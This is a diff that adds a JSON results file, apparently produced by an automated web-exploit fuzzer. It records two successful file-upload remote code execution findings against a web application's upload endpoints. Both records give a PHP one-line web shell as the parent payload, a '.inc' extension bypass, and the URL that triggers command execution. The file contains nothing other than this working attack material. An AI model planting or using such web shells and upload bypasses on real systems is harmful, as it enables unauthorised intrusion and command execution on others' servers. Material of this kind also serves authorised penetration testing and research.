@@ -1,0 +1,30 @@
+[
+  {
+    "payload": "UPLOAD:test.inc \u2192 /uploads/test.inc?c=id",
+    "endpoint": "/?action=upload",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.inc"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775348854.180491
+  },
+  {
+    "payload": "UPLOAD:test.inc \u2192 /uploads/test.inc?c=id",
+    "endpoint": "/?action=files",
+    "param": "file",
+    "vuln_type": "file_upload",
+    "rce": true,
+    "fitness": 1.0,
+    "mutations_from_parent": [
+      "extension_bypass:.inc"
+    ],
+    "parent_payload": "<?php system($_GET[\"c\"]); ?>",
+    "generation": 0,
+    "discovery_time": 1775348857.083275
+  }
+]
